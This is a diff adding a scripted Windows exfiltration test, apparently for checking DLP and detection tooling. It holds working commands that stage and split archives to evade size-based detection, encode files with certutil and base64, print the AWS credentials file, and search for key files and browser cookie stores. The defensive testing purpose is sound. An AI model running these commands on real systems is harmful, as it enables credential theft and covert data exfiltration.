@@ -1,0 +1,245 @@
+# Advanced File Transfer and Exfiltration Testing
+# Sophisticated patterns for testing DLP and exfiltration detection
+
+checkpoint Advanced_FileTransfer_Start
+
+# ============================================
+# SETUP AND RECONNAISSANCE
+# ============================================
+log Setting up advanced file transfer tests
+
+# Enumerate drives and volumes
+cmd wmic logicaldisk get name,size,freespace
+sleep 2000
+
+# Find interesting file types
+powershell Get-ChildItem -Path C:\ -Include *.docx,*.xlsx,*.pdf -Recurse -ErrorAction SilentlyContinue | Select-Object -First 10
+sleep 3000
+
+checkpoint Recon_Complete
+
+# ============================================
+# ALTERNATE DATA STREAMS (ADS)
+# ============================================
+log Testing Alternate Data Streams operations
+
+# Create file with ADS
+cmd echo "Normal content" > C:\Temp\normal.txt
+sleep 1000
+cmd echo "Hidden content" > C:\Temp\normal.txt:hidden.txt
+sleep 2000
+
+# List files with ADS
+cmd dir /r C:\Temp\
+sleep 2000
+
+# Download file with ADS
+download C:\Temp\normal.txt downloads\ads-test.txt
+sleep 2000
+
+checkpoint ADS_Test_Complete
+wait 2
+
+# ============================================
+# STAGED EXFILTRATION
+# ============================================
+log Testing staged exfiltration patterns
+
+# Stage 1: Collect files to staging directory
+mkdir C:\Temp\Staging
+sleep 1000
+
+# Stage 2: Copy interesting files
+copy C:\Users\Public\Documents\*.txt C:\Temp\Staging\
+sleep 2000
+
+# Stage 3: Compress staged data
+powershell Compress-Archive -Path C:\Temp\Staging -DestinationPath C:\Temp\staged.zip -CompressionLevel Optimal
+sleep 3000
+
+# Stage 4: Split archive (evade size-based detection)
+cmd powershell -Command "$bytes = [System.IO.File]::ReadAllBytes('C:\Temp\staged.zip'); $chunkSize = 1048576; $chunks = [Math]::Ceiling($bytes.Length / $chunkSize); for($i=0; $i -lt $chunks; $i++){$start = $i * $chunkSize; $length = [Math]::Min($chunkSize, $bytes.Length - $start); [System.IO.File]::WriteAllBytes(\"C:\Temp\part$i.dat\", $bytes[$start..($start+$length-1)])}"
+sleep 5000
+
+# Stage 5: Download parts
+download C:\Temp\part0.dat downloads\exfil-part0.dat
+sleep 2000
+
+checkpoint Staged_Exfiltration_Complete
+
+# ============================================
+# LIVING OFF THE LAND FILE TRANSFERS
+# ============================================
+log Testing LOLBIN file transfer methods
+
+# Using certutil (common LOLBIN for encoding)
+cmd certutil -encode C:\Temp\normal.txt C:\Temp\encoded.txt
+sleep 2000
+download C:\Temp\encoded.txt downloads\certutil-encoded.txt
+sleep 2000
+
+# Using PowerShell base64 encoding
+powershell [Convert]::ToBase64String([IO.File]::ReadAllBytes('C:\Temp\normal.txt')) | Out-File C:\Temp\b64.txt
+sleep 2000
+download C:\Temp\b64.txt downloads\b64-encoded.txt
+sleep 2000
+
+# Using makecab for compression
+cmd makecab C:\Temp\normal.txt C:\Temp\compressed.cab
+sleep 2000
+download C:\Temp\compressed.cab downloads\makecab-test.cab
+sleep 2000
+
+checkpoint LOLBIN_Transfer_Complete
+wait 2
+
+# ============================================
+# SHADOW COPY ABUSE
+# ============================================
+log Testing shadow copy access patterns
+
+# List shadow copies
+cmd vssadmin list shadows
+sleep 3000
+
+# Attempt to access shadow copy (requires admin)
+powershell Get-WmiObject Win32_ShadowCopy | Select-Object -First 1
+sleep 2000
+
+checkpoint Shadow_Copy_Test_Complete
+
+# ============================================
+# NAMED PIPE FILE OPERATIONS
+# ============================================
+log Testing named pipe patterns
+
+# List named pipes
+powershell Get-ChildItem -Path "\\.\pipe\" | Select-Object Name
+sleep 2000
+
+# Check for specific pipes
+powershell Test-Path "\\.\pipe\winreg"
+sleep 1000
+
+checkpoint Named_Pipe_Test_Complete
+
+# ============================================
+# CREDENTIAL AND SENSITIVE FILE HUNTING
+# ============================================
+log Testing credential file discovery patterns
+
+# Search for credential files
+cmd dir /s /b C:\*.config 2>nul | findstr /i "web.config app.config"
+sleep 3000
+
+# Search for database files
+cmd dir /s /b C:\*.db C:\*.sqlite C:\*.mdb 2>nul | Select-Object -First 5
+sleep 3000
+
+# Search for key files
+cmd dir /s /b C:\*.key C:\*.pem C:\*.pfx 2>nul | Select-Object -First 5
+sleep 3000
+
+# Check for AWS credentials
+cmd type %USERPROFILE%\.aws\credentials 2>nul
+sleep 2000
+
+checkpoint Credential_Hunt_Complete
+wait 2
+
+# ============================================
+# BROWSER DATA EXFILTRATION
+# ============================================
+log Testing browser data exfiltration patterns
+
+# Chrome cookies location
+cmd dir "%LOCALAPPDATA%\Google\Chrome\User Data\Default\Cookies"
+sleep 2000
+
+# Firefox profile data
+powershell Get-ChildItem "$env:APPDATA\Mozilla\Firefox\Profiles" -Filter "*.sqlite"
+sleep 2000
+
+# Edge data
+cmd dir "%LOCALAPPDATA%\Microsoft\Edge\User Data\Default"
+sleep 2000
+
+checkpoint Browser_Data_Test_Complete
+
+# ============================================
+# OFFICE DOCUMENT OPERATIONS
+# ============================================
+log Testing Office document operations
+
+# Search for Office documents
+powershell Get-ChildItem -Path C:\Users -Include *.docx,*.xlsx,*.pptx -Recurse -ErrorAction SilentlyContinue | Select-Object -First 10 FullName,Length,LastWriteTime
+sleep 3000
+
+# Check for recent documents
+cmd dir "%APPDATA%\Microsoft\Office\Recent"
+sleep 2000
+
+checkpoint Office_Docs_Complete
+
+# ============================================
+# NETWORK SHARE ENUMERATION
+# ============================================
+log Testing network share operations
+
+# Enumerate all shares
+cmd net view \\%COMPUTERNAME%
+sleep 2000
+
+# Check share permissions
+cmd icacls \\%COMPUTERNAME%\C$
+sleep 2000
+
+# Test admin share access
+powershell Test-Path "\\$env:COMPUTERNAME\ADMIN$"
+sleep 1500
+
+checkpoint Network_Share_Complete
+
+# ============================================
+# USB AND REMOVABLE MEDIA
+# ============================================
+log Testing removable media patterns
+
+# List USB devices
+cmd wmic diskdrive where "MediaType='Removable Media'" get Model,Size,InterfaceType
+sleep 2000
+
+# Check for removable drives
+powershell Get-WmiObject Win32_LogicalDisk | Where-Object {$_.DriveType -eq 2}
+sleep 2000
+
+checkpoint USB_Test_Complete
+
+# ============================================
+# CLEANUP
+# ============================================
+log Cleaning up test artifacts
+
+# Remove test files
+delete C:\Temp\normal.txt
+delete C:\Temp\encoded.txt
+delete C:\Temp\b64.txt
+delete C:\Temp\compressed.cab
+delete C:\Temp\staged.zip
+cmd del /f /q C:\Temp\part*.dat 2>nul
+sleep 2000
+
+# Remove staging directory
+cmd rmdir /s /q C:\Temp\Staging 2>nul
+wait 1
+
+checkpoint Advanced_Cleanup_Complete
+
+# ============================================
+# FINAL VALIDATION
+# ============================================
+log Advanced file transfer tests completed
+cmd echo Advanced tests finished at %date% %time%
+
+checkpoint Advanced_FileTransfer_Complete
+log All advanced file transfer tests completed successfully
